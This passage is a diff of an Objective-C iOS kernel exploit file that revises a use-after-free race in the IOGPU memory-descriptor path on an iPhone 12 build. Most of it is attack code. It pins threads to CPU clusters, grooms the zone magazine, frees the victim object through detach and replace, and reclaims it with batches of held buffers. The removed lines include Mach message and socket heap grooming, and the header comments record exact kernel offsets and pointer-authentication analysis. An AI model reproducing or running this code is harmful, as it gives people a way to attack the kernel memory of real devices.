@@ -1,30 +1,37 @@
 //
-//  P017ConfusedDeputy.m
-//  P007OpenOnly
+//  P017ConfusedDeputy.m — p017v2 (CVE-2026-64788 GMD MD missing-retain race, iPhone13,2 / 23F77 ONLY)
 //
-//  fix16: Stabilized magazine + slower A (widen fn4 window)
-//  Target: iPhone13,2 A14 iOS 26.5/23F77
+//  fix21 ("p017v5-fix21-livehold-splitcpu") — static + code audit of fix20 on 23F77 binaries:
+//   1. autda binds vptr to HEAP ADDRESS P itself, not kernel slide:
+//        fn4 (0x95c9554..0x95c9560) and IOSurface assign_shared_ptr (0x9857cb8..0x9857cc4) both do:
+//          ldr x16, [obj]; mov x17, obj; movk x17, #0xcda1, lsl #48; autda x16, x17
+//      => NO copied vptr, kmsg, inpcb, or attacker-data reclaim at P can EVER pass autda — only a
+//         real C++ IOGeneralMemoryDescriptor (0xb0, type 0x80 class) constructed AT P passes.
+//         kslide cannot forge this signature. fix20's D-thread cross-zone inpcb/kmsg/page-return churn
+//         caused the far=0x00200000000000b0 / ...0048 PAC-fail panics and stole magazine slots. C and D removed.
+//   2. fix20 pinned A(tag2), B(tag2), C1(tag2), C2(tag2), D(tag2) all to affinity tag 2 -> B starved (B=0 windows).
+//      fix21: A on tag 1, B alone on tag 2 (split cluster). Only B touches the GMD magazine on tag 2.
+//   3. fix20 B dropped its single reclaimed GMD after a 500-cycle spin and did vm_allocate + memset(0x4000)
+//      inside create_resource before zalloc. fix21 preallocates all backing pages ONCE before race and
+//      B allocates an 8-GMD LIVE-HOLD batch immediately after replace (no drop until hold window ends).
+//   4. fix20's A "750-cycle spin widens fn4 window" ran in USERSPACE AFTER sel36 returned (widens nothing).
+//      Real window is kernel-side inside fn4 between raw load (0x95c9544) and consumer assign_shared_ptr
+//      (via 0x985fbb8 -> 0x985fc18 bl 0x9857c88 -> 0x9857cd8), spanning IOSurface creation + ~15 calls.
+//      A now runs a tight sel36 loop on tag 1.
+//   5. replace_backing_bytes (0x95e20d4) verified: locks SysMemory+0x48 (fn4 takes NO SysMemory lock),
+//      allocs NEW GMD at 0x95e2174, releases old MD (vt+0x28) at 0x95e219c, then stores NEW into +0x90 at 0x95e21a4.
+//      0x9e65808 in sel36/sel8 thunks is a per-thread TLS slot exchange (not a mutex — refutes "device lock" claim).
+//   6. No logging or F_FULLFSYNC in worker threads (fix20 logged+F_FULLFSYNC on replace errors inside B loop!).
+//      Monitor thread writes POSIX fd every 200ms with F_FULLFSYNC once/sec. p017_noarm.txt checked mid-race.
 //
-//  RACE (fix16):
-//    CPU_A (tag 1): A = continuous sel36 → fn4 → ldr [SysMemory+0x90] → taggedRetain(P)
-//                   A has 750-cycle spin after each sel36 to widen fn4 window
-//    CPU_B (tag 2): B = detach+replace (zfree P) + 5-syscall pre-position + 1-syscall reclaim
-//                   C = 2 threads of continuous create+drop (magazine cycling on CPU_B)
+//  HONEST CEILING: even a clean live-GMD win (consumer calls vt+0x48/vt+0x50 on reclaimed live GMD at P) is
+//  user<->user IOMD confused deputy (IOSurface+0x30 <- user GMD). W (write into non-MD kalloc) and S (Shape-1
+//  kernel-describing MD occupant) remain closed per notes 05/68 and packs 33–40. Panic != KRW, cd8 != KRW.
+//  hasKread stays NO until kread32(kbase)==0xfeedfacf (this probe never sets hasKread).
 //
-//    A and B are CONCURRENT on different CPUs.
-//    B and C are on the SAME CPU (same magazine for reclaim).
-//
-//    For cd8: B's zfree(P) + C/B reclaim must complete before A's taggedRetain(P).
-//    A's fn4 window (~10-20µs) widened by 750-cycle spin (~3µs).
-//    B's reclaim (1 syscall ~1-5µs) should fit.
-//
-//  MAGAZINE MECHANICS:
-//    zfree → push to same-CPU free half (LIFO)
-//    If free full → SWAP (free→alloc, alloc→free), then push
-//    zalloc → pop from same-CPU alloc half (LIFO)
-//    If alloc empty → go to zone (or depot)
-//
-//  NOT KRW. Diagnostic only. Panic = race won (classify PC).
+//  Arm-file law: kill switch p017_noarm.txt -> once-latch -> SKU gate -> log open (O_APPEND, no wipe).
+//  Race is gated by p017_arm.txt (ARMORY toggle available). Unarmed runs non-racing calib smoke only.
+//  ONE tap per force-quit. hasKread=NO always.
 //
 
 #import "P017ConfusedDeputy.h"
@@ -47,7 +54,6 @@
 #include <fcntl.h>
 #include <stdio.h>
 #include <stdarg.h>
-#include <time.h>
 #include <stdatomic.h>
 
 typedef kern_return_t (*p017_iocall_t)(
@@ -67,39 +73,33 @@ static p017_detach_t   p017_detach_fn = NULL;
 static p017_replace_t  p017_replace_fn = NULL;
 static p017_gettype_t  p017_gettype_fn = NULL;
 
-// ═══════════════════════════════════════════════════════════════
-// VERIFIED 23F77 CONSTANTS
-// ═══════════════════════════════════════════════════════════════
-
 #define P017_SEL36              A14_23F77_IOGPU_SEL36
 #define P017_SEL36_SCIN         A14_23F77_IOGPU_SEL36_SCIN
 #define P017_SEL36_SCOUT        A14_23F77_IOGPU_SEL36_SCOUT
 #define P017_RES_TYPE           A14_23F77_IOGPU_RES_TYPE_BYTES
 #define P017_RES_SIZE           A14_23F77_IOGPU_RES_SIZE
 #define P017_SEL36_LEN          A14_23F77_IOGPU_SEL36_LEN
-#define P017_RACE_SEC           60
-#define P017_REPORT_MS          100
-#define P017_ITER_FLUSH_MASK    0xff
-#define P017_AFFINITY_TAG_A     2   /* A: sel36 victim — CPU_A */
-#define P017_AFFINITY_TAG_B     2   /* B: freer + C: spray — CPU_B */
-#define P017_NUM_SPRAY_THREADS  2   /* FIX16: 2 C threads for magazine cycling */
 #define P017_MAG_CAP            A14_23F77_ZONE_MAGAZINE_CAP
-#define P017_RECLAIM_SPIN       500
-#define P017_A_SPIN             750 /* FIX16: A's spin to widen fn4 window */
-#define P017_BUILD              "p017v4-fix20-kmsg-groom"
+
+#define P017_RACE_SEC           30
+#define P017_REPORT_MS          200
+#define P017_ITER_FLUSH_MASK    0xff
+#define P017_AFFINITY_TAG_A     1     /* A holder on tag 1 (own cluster) */
+#define P017_AFFINITY_TAG_B     2     /* B freer+reclaim alone on tag 2 */
+#define P017_POOL_N             64
+#define P017_HOLD_N             8     /* live GMDs held simultaneously across hold window */
+#define P017_HOLD_SPIN          40000 /* ~tens of us hold window on P-core, vs 500 in fix20 */
+#define P017_BUILD              "p017v5-fix21-livehold-splitcpu"
 #ifndef THREAD_AFFINITY_POLICY_COUNT
 #define THREAD_AFFINITY_POLICY_COUNT 1
 #endif
 
 #define P017_RES_ID_OFF         A14_23F77_IOGPU_RES_ID_OFF
-#define P017_RES_DEVW_OFF      A14_23F77_IOGPU_RES_DEVW_OFF
+#define P017_RES_DEVW_OFF       A14_23F77_IOGPU_RES_DEVW_OFF
 #define P017_DEVW_CONN_OFF      A14_23F77_IOGPU_DEVW_CONN_OFF
 
-// ═══════════════════════════════════════════════════════════════
-// STATE
-// ═══════════════════════════════════════════════════════════════
-
-static FILE *p017_fp = NULL;
+static int p017_fd = -1;
+static pthread_mutex_t p017_log_mu = PTHREAD_MUTEX_INITIALIZER;
 static volatile int p017_stop = 0;
 static volatile int p017_race_start = 0;
 
@@ -109,88 +109,48 @@ static mach_port_t p017_device_conn = 0;
 static id<MTLBuffer> p017_persistent_buf = nil;
 static void *p017_persistent_ref = NULL;
 static uint32_t p017_res_id = 0;
-
 static void *p017_repl_page = NULL;
 
-static volatile long p017_a_iters = 0;
-static volatile long p017_b_iters = 0;
-static volatile long p017_c_iters = 0;
-static volatile long p017_d_iters = 0;   /* FIX18: gc-pressure thread */
-static volatile long p017_d_errs = 0;
-#import <sys/socket.h>
-#import <netinet/in.h>
-static volatile int p017_a_errs = 0;
-static volatile int p017_b_errs = 0;
-static volatile int p017_c_errs = 0;
-static mach_port_t p017_thread_a_port = MACH_PORT_NULL;
+static void *p017_pool_pages[P017_POOL_N];
+static int p017_pool_n = 0;
 
-// ═══════════════════════════════════════════════════════════════
-// LOGGING
-// ═══════════════════════════════════════════════════════════════
+static volatile long p017_a_iters = 0;   /* A sel36 kr==0 count */
+static volatile long p017_b_iters = 0;   /* B completed hold cycles */
+static volatile int p017_a_errs = 0;     /* A sel36 kr!=0 count */
+static volatile int p017_b_errs = 0;     /* B detach/replace errors (no file I/O in B) */
+static volatile uint32_t p017_last_krA = 0;
+static volatile uint32_t p017_last_krB = 0;
 
-static void p017_log_sync(void) {
-    if (!p017_fp) return;
-    fflush(p017_fp);
-    int fd = fileno(p017_fp);
-    if (fd >= 0) fcntl(fd, F_FULLFSYNC);
-}
-
-static void p017_log(NSString *fmt, ...) NS_FORMAT_FUNCTION(1,2);
-static void p017_log(NSString *fmt, ...) {
-    if (!p017_fp) {
-        NSString *docs = [NSSearchPathForDirectoriesInDomains(
-            NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
-        NSString *path = [docs stringByAppendingPathComponent:
-            @"p017_confused_deputy_log.txt"];
-        p017_fp = fopen(path.UTF8String, "w");
-        if (p017_fp) {
-            setvbuf(p017_fp, NULL, _IONBF, 0);
-            fprintf(p017_fp, "=== p017 v2 session %s build=%s ===\n",
-                    LabLocalMilitaryNow().UTF8String, P017_BUILD);
-            p017_log_sync();
+static void p017_log_raw(const char *line, BOOL fullSync) {
+    pthread_mutex_lock(&p017_log_mu);
+    if (p017_fd >= 0 && line) {
+        size_t n = strlen(line);
+        const char *p = line;
+        while (n > 0) {
+            ssize_t w = write(p017_fd, p, n);
+            if (w <= 0) break;
+            p += w; n -= (size_t)w;
         }
+        if (fullSync) (void)fcntl(p017_fd, F_FULLFSYNC);
     }
+    pthread_mutex_unlock(&p017_log_mu);
+}
+
+static void p017_log(NSString *fmt, ...) {
+    if (p017_fd < 0) return;
     va_list ap; va_start(ap, fmt);
     NSString *msg = [[NSString alloc] initWithFormat:fmt arguments:ap];
     va_end(ap);
-    if (p017_fp) {
-        fprintf(p017_fp, "%s\n", msg.UTF8String);
-        p017_log_sync();
-    }
-    NSLog(@"p017 %@", msg);
+    p017_log_raw([[msg stringByAppendingString:@"\n"] UTF8String], YES);
 }
-
-static void p017_log_rate(NSString *fmt, ...) NS_FORMAT_FUNCTION(1,2);
-static void p017_log_rate(NSString *fmt, ...) {
-    static int rate_n = 0;
-    if (!p017_fp) return;
-    va_list ap; va_start(ap, fmt);
-    NSString *msg = [[NSString alloc] initWithFormat:fmt arguments:ap];
-    va_end(ap);
-    fprintf(p017_fp, "%s\n", msg.UTF8String);
-    if ((++rate_n % 10) == 0)
-        p017_log_sync();
-    else
-        fflush(p017_fp);
-}
-
-// ═══════════════════════════════════════════════════════════════
-// THREAD POLICY — affinity tag parameter for split CPU
-// ═══════════════════════════════════════════════════════════════
 
 static void p017_set_thread_policy_tag(int tag) {
     thread_affinity_policy_data_t aff_policy;
     aff_policy.affinity_tag = tag;
-    thread_policy_set(mach_thread_self(),
-                      THREAD_AFFINITY_POLICY,
-                      (thread_policy_t)&aff_policy,
-                      THREAD_AFFINITY_POLICY_COUNT);
+    (void)thread_policy_set(mach_thread_self(), THREAD_AFFINITY_POLICY,
+                            (thread_policy_t)&aff_policy, THREAD_AFFINITY_POLICY_COUNT);
     pthread_set_qos_class_self_np(QOS_CLASS_USER_INTERACTIVE, 0);
 }
-
-// ═══════════════════════════════════════════════════════════════
-// METAL / IOGPU HELPERS
-// ═══════════════════════════════════════════════════════════════
 
 static id p017_unwrap(id obj) {
     for (int i = 0; i < 8; i++) {
@@ -246,8 +206,7 @@ static void *p017_ref(id buf) {
 }
 
 static uint32_t p017_res_id_from(void *res) {
-    if (!res) return 0;
-    return *(uint32_t *)((uint8_t *)res + P017_RES_ID_OFF);
+    return res ? *(uint32_t *)((uint8_t *)res + P017_RES_ID_OFF) : 0;
 }
 
 static uint32_t p017_res_conn_from(void *res) {
@@ -255,6 +214,28 @@ static uint32_t p017_res_conn_from(void *res) {
     void *devw = p017_strip(*(void **)((uint8_t *)res + P017_RES_DEVW_OFF));
     if (!p017_is_heap(devw)) return 0;
     return *(uint32_t *)((uint8_t *)devw + P017_DEVW_CONN_OFF);
+}
+
+static int p017_setup_pool(void) {
+    if (p017_pool_n == P017_POOL_N) return 0;
+    for (int i = p017_pool_n; i < P017_POOL_N; i++) {
+        vm_address_t pg = 0;
+        if (vm_allocate(mach_task_self(), &pg, P017_RES_SIZE, VM_FLAGS_ANYWHERE) != KERN_SUCCESS || !pg) {
+            return -1;
+        }
+        memset((void *)pg, 0x41, P017_RES_SIZE);
+        p017_pool_pages[i] = (void *)pg;
+        p017_pool_n++;
+    }
+    if (!p017_repl_page) {
+        vm_address_t pg = 0;
+        if (vm_allocate(mach_task_self(), &pg, P017_RES_SIZE, VM_FLAGS_ANYWHERE) != KERN_SUCCESS || !pg) {
+            return -1;
+        }
+        memset((void *)pg, 0x43, P017_RES_SIZE);
+        p017_repl_page = (void *)pg;
+    }
+    return 0;
 }
 
 static int p017_setup_metal(void) {
@@ -266,7 +247,6 @@ static int p017_setup_metal(void) {
         p017_log(@"[setup] dlsym IOConnectCallMethod FAILED");
         return -1;
     }
-
     void *iogpu = dlopen("/System/Library/PrivateFrameworks/IOGPU.framework/IOGPU", RTLD_LAZY);
     if (!iogpu) iogpu = dlopen("/System/Library/Frameworks/IOGPU.framework/IOGPU", RTLD_LAZY);
     if (!iogpu) {
@@ -281,110 +261,65 @@ static int p017_setup_metal(void) {
         p017_log(@"[setup] IOGPU syms FAILED");
         return -1;
     }
-
     p017_mtl_device = MTLCreateSystemDefaultDevice();
     if (!p017_mtl_device) {
         p017_log(@"[setup] MTLCreateSystemDefaultDevice FAILED");
         return -1;
     }
-    p017_log(@"[setup] Metal device created");
-
     id mtlDev = p017_unwrap(p017_mtl_device);
     void *devRef = p017_strip(p017_ivar(mtlDev, "_deviceRef"));
-    uint32_t dconn = 0;
-    if (p017_is_heap(devRef) && p017_dev_conn_fn)
-        dconn = p017_dev_conn_fn(devRef);
-    p017_log(@"[setup] _deviceRef=%p heap=%d dconn=%u",
-             devRef, p017_is_heap(devRef), dconn);
+    uint32_t dconn = (p017_is_heap(devRef) && p017_dev_conn_fn) ? p017_dev_conn_fn(devRef) : 0;
     p017_device_conn = dconn;
-    if (!dconn) {
-        p017_log(@"[setup] DeviceGetConnect=0 — will use resource conn after create");
-    } else {
-        p017_log(@"[setup] IOGPU device conn=%u", (unsigned)p017_device_conn);
-    }
-
-    if (!p017_repl_page) {
-        vm_address_t pg = 0;
-        if (vm_allocate(mach_task_self(), &pg, P017_RES_SIZE, VM_FLAGS_ANYWHERE) != KERN_SUCCESS || !pg) {
-            p017_log(@"[setup] replace-page vm_allocate FAILED");
-            return -1;
-        }
-        memset((void *)pg, 0x43, P017_RES_SIZE);
-        p017_repl_page = (void *)pg;
-    }
-
+    p017_log(@"[setup] Metal ok _deviceRef=%p dconn=%u pool_pages=%d (preallocated, no vm_alloc/memset in race)",
+             devRef, (unsigned)dconn, p017_pool_n);
     return 0;
 }
 
-static id<MTLBuffer> p017_create_resource(uint32_t *out_id, int verbose) {
-    vm_address_t pg = 0;
-    if (vm_allocate(mach_task_self(), &pg, P017_RES_SIZE, VM_FLAGS_ANYWHERE) != KERN_SUCCESS || !pg) {
-        if (verbose) p017_log(@"[create] vm_allocate FAILED");
-        return nil;
-    }
-    memset((void *)pg, 0x41, P017_RES_SIZE);
-
+// Fast create on a preallocated page: NO vm_allocate, NO memset, NO deallocation of page.
+static id<MTLBuffer> p017_create_from_page(void *pg, uint32_t *out_id, int verbose) {
+    if (!pg || !p017_mtl_device) return nil;
     id<MTLBuffer> buf = [p017_mtl_device
-        newBufferWithBytesNoCopy:(void *)pg
+        newBufferWithBytesNoCopy:pg
         length:P017_RES_SIZE
         options:MTLResourceStorageModeShared
         deallocator:^(void *ptr, NSUInteger n) {
-            vm_deallocate(mach_task_self(), (vm_address_t)ptr, (vm_size_t)n);
+            (void)ptr; (void)n;   /* pool owns pages; pages freed once at end of tap */
         }];
     if (!buf) {
         if (verbose) p017_log(@"[create] newBufferWithBytesNoCopy FAILED");
-        vm_deallocate(mach_task_self(), pg, P017_RES_SIZE);
         return nil;
     }
-
-    void *ref = p017_ref(buf);
-    uint32_t typ = (ref && p017_gettype_fn) ? p017_gettype_fn(ref) : 0;
-    uint32_t rid = p017_res_id_from(ref);
-    uint32_t rconn = p017_res_conn_from(ref);
-    if (verbose)
-        p017_log(@"[create] type=0x%x id=%u ref=%p rconn=%u", typ, rid, ref, rconn);
-    if (!ref || typ != P017_RES_TYPE || !rid) {
-        if (verbose) p017_log(@"[create] need type 0x80 + non-zero id");
-        return nil;
+    if (verbose) {
+        void *ref = p017_ref(buf);
+        uint32_t typ = (ref && p017_gettype_fn) ? p017_gettype_fn(ref) : 0;
+        uint32_t rid = p017_res_id_from(ref);
+        uint32_t rconn = p017_res_conn_from(ref);
+        p017_log(@"[create] type=0x%x (want 0x%x) id=%u ref=%p rconn=%u", typ, P017_RES_TYPE, rid, ref, rconn);
+        if (!ref || typ != P017_RES_TYPE || !rid) return nil;
+        if (out_id) *out_id = rid;
     }
-    if (out_id) *out_id = rid;
     return buf;
-}
-
-static void p017_drop_resource(id<MTLBuffer> __strong *buf) {
-    if (buf && *buf) {
-        if (*buf == p017_persistent_buf)
-            p017_persistent_ref = NULL;
-        *buf = nil;
-    }
 }
 
 static kern_return_t p017_sel36(uint32_t id) {
     uint64_t scalars[P017_SEL36_SCIN] = { id, 0, P017_SEL36_LEN };
     uint64_t out = 0;
     uint32_t outCnt = P017_SEL36_SCOUT;
-
     if (!p017_iocall || !p017_device_conn) return KERN_FAILURE;
-    return p017_iocall(
-        p017_device_conn,
-        P017_SEL36,
-        scalars, P017_SEL36_SCIN,
-        NULL, 0,
-        &out, &outCnt,
-        NULL, NULL);
+    return p017_iocall(p017_device_conn, P017_SEL36,
+                       scalars, P017_SEL36_SCIN, NULL, 0, &out, &outCnt, NULL, NULL);
 }
 
-static int p017_detach_replace(id<MTLBuffer> buf) {
-    (void)buf;
+// Numeric error codes ONLY — never logs or touches disk from worker threads.
+static int p017_detach_replace(void) {
     void *ref = p017_persistent_ref;
-    if (!ref && buf) ref = p017_ref(buf);
-    if (!ref || !p017_detach_fn || !p017_replace_fn || !p017_repl_page)
-        return -1;
+    if (!ref && p017_persistent_buf) ref = p017_ref(p017_persistent_buf);
+    if (!ref || !p017_detach_fn || !p017_replace_fn || !p017_repl_page) return -1;
     int d = p017_detach_fn(ref);
     int r = p017_replace_fn(ref, p017_repl_page, (uint64_t)P017_RES_SIZE);
     if (d != 0 || r != 0) {
-        p017_log(@"[detach+replace] detach=%d replace=%d", d, r);
-        return -1;
+        p017_last_krB = ((uint32_t)d << 16) ^ (uint32_t)r;
+        return -2;
     }
     p017_persistent_ref = ref;
     return 0;
@@ -404,325 +339,78 @@ static int p017_spawn(pthread_t *th, void *(*fn)(void *), void *arg) {
     return e;
 }
 
-static void p017_mag_cycle(void) {
-    for (int i = 0; i < (int)P017_MAG_CAP; i++) {
-        uint32_t sid = 0;
-        id<MTLBuffer> b = p017_create_resource(&sid, 0);
-        if (b) p017_drop_resource(&b);
-    }
-}
-
-// ═══════════════════════════════════════════════════════════════
-// THREAD A — CPU_A (tag 1) — continuous sel36 with widened fn4 window
-// ═══════════════════════════════════════════════════════════════
-
+// THREAD A — tag 1: tight sel36 loop (real kernel fn4 window already spans IOSurface setup -> assign_shared_ptr).
 static void *p017_thread_a(void *arg) {
     (void)arg;
-    p017_set_thread_policy_tag(P017_AFFINITY_TAG_A);  /* CPU_A */
-    p017_thread_a_port = mach_thread_self();
+    p017_set_thread_policy_tag(P017_AFFINITY_TAG_A);
     p017_park_until_go();
-    if (p017_stop) return NULL;
-
-    long local_iter = 0;
+    long local_ok = 0;
     int local_err = 0;
-
     while (!p017_stop) {
         kern_return_t kr = p017_sel36(p017_res_id);
-        if (kr == 0) local_iter++;
-        else         local_err++;
-
-        /* FIX16: Widen fn4 window — 750 cycles (~3µs)
-              This gives B more time to reclaim P before A's taggedRetain */
-        for (volatile int i = 0; i < P017_A_SPIN; i++) {
-            __asm__ __volatile__("" ::: "memory");
-        }
-
-        if ((local_iter & P017_ITER_FLUSH_MASK) == 0) {
-            p017_a_iters += local_iter;
-            p017_a_errs += local_err;
-            local_iter = 0;
-            local_err = 0;
+        if (kr == 0) local_ok++;
+        else { local_err++; p017_last_krA = (uint32_t)kr; }
+        if (((local_ok + local_err) & P017_ITER_FLUSH_MASK) == 0) {
+            p017_a_iters += local_ok; p017_a_errs += local_err;
+            local_ok = 0; local_err = 0;
         }
     }
-
-    p017_a_iters += local_iter;
-    p017_a_errs += local_err;
+    p017_a_iters += local_ok; p017_a_errs += local_err;
     return NULL;
 }
 
-// ═══════════════════════════════════════════════════════════════
-// THREAD B — CPU_B (tag 2) — detach+replace + stabilized pre-position
-// ═══════════════════════════════════════════════════════════════
-
+// THREAD B — tag 2 alone: pre-position -> detach+replace (zfree P) -> immediate 8-GMD LIVE batch -> hold window -> drop.
 static void *p017_thread_b(void *arg) {
     (void)arg;
-    p017_set_thread_policy_tag(P017_AFFINITY_TAG_B);  /* CPU_B */
+    p017_set_thread_policy_tag(P017_AFFINITY_TAG_B);
     p017_park_until_go();
-    if (p017_stop) return NULL;
-
-    /* Prime THIS cpu's magazine before first replace */
-    p017_mag_cycle();
-
-    long local_iter = 0;
-    int local_err = 0;
-    id<MTLBuffer> held = nil;
 
     while (!p017_stop) {
-        /* 0. RECLAIM-TOPOLOGY FIX (fix17): pre-position = MAG_CAP-1 create+drop.
-              Magazine = two halves, LIFO, SWAP at cap (8). fix16's 5 left the
-              free half at 6/8 after zfree(P) — P never crossed to the alloc
-              half, so the 1-syscall pop could NEVER pop P ("P stayed on free
-              half" locked finding). With cap-1 pre-position, P's zfree push is
-              the 8th = the SWAP trigger → P = LIFO TOP of the new alloc half
-              → the next create pops P deterministically. */
+        /* 1. Pre-position magazine on this CPU (only thread touching this zone on tag 2). */
         for (int i = 0; i < (int)P017_MAG_CAP - 1; i++) {
-            uint32_t sid = 0;
-            id<MTLBuffer> tmp = p017_create_resource(&sid, 0);
-            if (tmp) {
-                p017_drop_resource(&tmp);
-            }
+            id<MTLBuffer> t = p017_create_from_page(p017_pool_pages[8 + (i % 16)], NULL, 0);
+            (void)t;   /* ARC releases t at end of each loop body -> paired create+drop */
         }
 
-        /* 1. detach+replace: zfree(current MD) inside kernel.
-              After this, P is on free half. free should be 6 (5+1). */
-        int kr = p017_detach_replace(p017_persistent_buf);
-        if (kr != 0) {
-            local_err++;
+        /* 2. Free old P on this CPU via replace (allocs new MD inside SysMemory lock, releases old MD at 0x95e219c). */
+        if (p017_detach_replace() != 0) {
+            p017_b_errs++;
             continue;
         }
-        local_iter++;
+        if (p017_stop) break;
 
-        /* 2. FAST RECLAIM — 1 syscall only:
-              a) hold: zalloc pops from alloc → may get P */
-        uint32_t sid = 0;
-        held = p017_create_resource(&sid, 0);  /* zalloc → pop P? */
+        /* 3. Immediate burst of 8 LIVE GMDs — kept alive together so P cannot be popped & re-freed by spray churn. */
+        id<MTLBuffer> held[P017_HOLD_N];
+        for (int j = 0; j < P017_HOLD_N; j++) held[j] = nil;
+        int made = 0;
+        for (int j = 0; j < P017_HOLD_N; j++) {
+            int pi = 24 + ((j + (int)(p017_b_iters & 0xf)) % 32);
+            held[j] = p017_create_from_page(p017_pool_pages[pi], NULL, 0);
+            if (held[j]) made++;
+        }
 
-        /* 3. Spin — let A's taggedRetain hit reclaimed P. */
-        for (volatile int i = 0; i < P017_RECLAIM_SPIN; i++) {
+        /* 4. Hold all live GMDs simultaneously for wide window — no file I/O, no alloc/free in window. */
+        for (volatile long s = 0; s < P017_HOLD_SPIN; s++) {
             __asm__ __volatile__("" ::: "memory");
+            if ((s & 0x3fff) == 0 && p017_stop) break;
         }
 
-        /* FIX17: release the held resource EVERY iteration. fix16 reassigned
-              `held` without dropping — one leaked GMD per iteration, unbounded
-              drift of the magazine state ("held" only dropped after loop). */
-        if (held) {
-            p017_drop_resource(&held);
-            held = nil;
-        }
-
-        if ((local_iter & P017_ITER_FLUSH_MASK) == 0) {
-            p017_b_iters += local_iter;
-            p017_b_errs += local_err;
-            local_iter = 0;
-            local_err = 0;
-        }
+        /* 5. Release batch after window closes. */
+        for (int j = P017_HOLD_N - 1; j >= 0; j--) held[j] = nil;
+        p017_b_iters += 1;
+        (void)made;
     }
-
-    p017_drop_resource(&held);
-    p017_b_iters += local_iter;
-    p017_b_errs += local_err;
     return NULL;
 }
-
-
-// ═══════════════════════════════════════════════════════════════
-// THREAD C — CPU_B (tag 2) — continuous create+drop
-// ═══════════════════════════════════════════════════════════════
-
-static void *p017_thread_c(void *arg) {
-    (void)arg;
-    p017_set_thread_policy_tag(P017_AFFINITY_TAG_B);  /* CPU_B — SAME as B */
-    p017_park_until_go();
-    if (p017_stop) return NULL;
-
-    long local_iter = 0;
-    int local_err = 0;
-
-    while (!p017_stop) {
-        uint32_t spray_id = 0;
-        id<MTLBuffer> spray_buf = p017_create_resource(&spray_id, 0);
-        if (!spray_buf) { local_err++; continue; }
-        p017_drop_resource(&spray_buf);
-        local_iter++;
-
-        if ((local_iter & P017_ITER_FLUSH_MASK) == 0) {
-            p017_c_iters += local_iter;
-            p017_c_errs += local_err;
-            local_iter = 0;
-            local_err = 0;
-        }
-    }
-
-    p017_c_iters += local_iter;
-    p017_c_errs += local_err;
-    return NULL;
-}
-
-// ═══════════════════════════════════════════════════════════════
-// THREAD D — CPU_B (tag 2) — FIX18: magazine-overflow GC pressure +
-// inpcb-claim churn. Two halves per iteration:
-//   (1) create 32 GMDs then drop ALL — the free half (cap 8) overflows 4x,
-//       spilling the depot/global path; freed 0xb0-packed pages return to
-//       the phys free pool via zone page-return (the GC-mediated path the
-//       old agent never tested — the only live route to a cross-zone
-//       aimed shape: A's stale [SysMemory+0x90] read hits whoever
-//       reclaimed the page, e.g. the inpcb zone).
-//   (2) 32 ICMPv6 socket create+close = inpcb-zone pressure claiming the
-//       returned pages (the cskrw pool law, borrowed; kernel-side MD
-//       decode 254/256: detach-bit + size-match + ranges=caller).
-// ═══════════════════════════════════════════════════════════════
-static volatile int p017_d_go = 0;
-
-/* FIX20: port-kind kmsg groom (p099-shaped): send+recv a descriptor
-   message of the profiled size class so the kernel kmsg buffer of EXACTLY
-   that kmalloc class allocates+frees inside our reclaim window. */
-static mach_port_t p017_kmsg_recv_port = MACH_PORT_NULL;
-
-static void p017_kmsg_groom_cycle(int sz_bytes) {
-    if (sz_bytes < 100) return;
-    if (p017_kmsg_recv_port == MACH_PORT_NULL) {
-        if (mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE,
-                               (mach_port_name_t *)&p017_kmsg_recv_port) != KERN_SUCCESS)
-            p017_kmsg_recv_port = MACH_PORT_NULL;
-        return;
-    }
-    mach_msg_size_t pad = (mach_msg_size_t)(sz_bytes - 44);   /* hdr 32 + desc 12 */
-    if (pad > 24000) pad = 24000;
-    struct {
-        mach_msg_header_t h;
-        mach_msg_body_t body;
-        mach_msg_port_descriptor_t port0;
-        uint8_t tail[24000];
-    } msg;
-    memset(&msg, 0, sizeof msg);
-    msg.h.msgh_bits = MACH_MSGH_BITS_COMPLEX |
-                      MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0);
-    msg.h.msgh_size = (mach_msg_size_t)(sizeof(mach_msg_header_t) +
-                       sizeof(mach_msg_body_t) + sizeof(mach_msg_port_descriptor_t) + pad);
-    msg.h.msgh_remote_port = p017_kmsg_recv_port;
-    msg.h.msgh_id = 0x1717;
-    msg.body.msgh_descriptor_count = 1;
-    msg.port0.name = p017_kmsg_recv_port;       /* send right to ourselves */
-    msg.port0.disposition = MACH_MSG_TYPE_COPY_SEND;
-    msg.port0.type = MACH_MSG_PORT_DESCRIPTOR;
-    (void)mach_msg(&msg.h, MACH_SEND_MSG, msg.h.msgh_size, 0,
-                   MACH_PORT_NULL, MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
-    (void)mach_msg(&msg.h, MACH_RCV_MSG, 0, sizeof msg, p017_kmsg_recv_port,
-                   1 /*ms*/, MACH_PORT_NULL);
-}
-
-/* FIX19: grooming profile from Documents/p017_d_profile.txt
-   "<burst> <gap_us> <mode>": mode 0 = fix18 continuous,
-   1 = paced (burst -> usleep(gap_us) reclaim window -> sockets),
-   2 = interleaved halves. Defaults 32/0/0. */
-static int p017_d_burst = 32;
-static int p017_d_gap_us = 0;
-static int p017_d_mode = 0;
-static int p017_d_kmsg_sz = 0;   /* FIX20: port-kind kmsg size class (0=off); e.g. 0x820 */
-
-static void p017_load_profile(void) {
-    NSString *docs = [NSSearchPathForDirectoriesInDomains(
-        NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
-    NSString *path = [docs stringByAppendingPathComponent:@"p017_d_profile.txt"];
-    NSString *txt = [NSString stringWithContentsOfFile:path
-        encoding:NSUTF8StringEncoding error:nil];
-    if (txt.length) {
-        NSArray *t = [txt componentsSeparatedByCharactersInSet:
-            [NSCharacterSet whitespaceAndNewlineCharacterSet]];
-        int b = t.count > 0 ? [t[0] intValue] : 32;
-        int g = t.count > 1 ? [t[1] intValue] : 0;
-        int m = t.count > 2 ? [t[2] intValue] : 0;
-        if (b > 0 && b <= 64) p017_d_burst = b;
-        if (g >= 0 && g <= 20000) p017_d_gap_us = g;
-        if (m >= 0 && m <= 2) p017_d_mode = m;
-        if (t.count > 3 && [(NSString *)t[3] length]) {
-            int k = (int)strtol([(NSString *)t[3] UTF8String], NULL, 0);
-            if (k >= 64 && k <= 4096) p017_d_kmsg_sz = k;
-        }
-    }
-    p017_log(@"[fix20] groom profile burst=%d gap_us=%d mode=%d kmsg_sz=0x%x (%@)",
-             p017_d_burst, p017_d_gap_us, p017_d_mode, p017_d_kmsg_sz,
-             p017_d_mode == 0 ? @"fix18-continuous" :
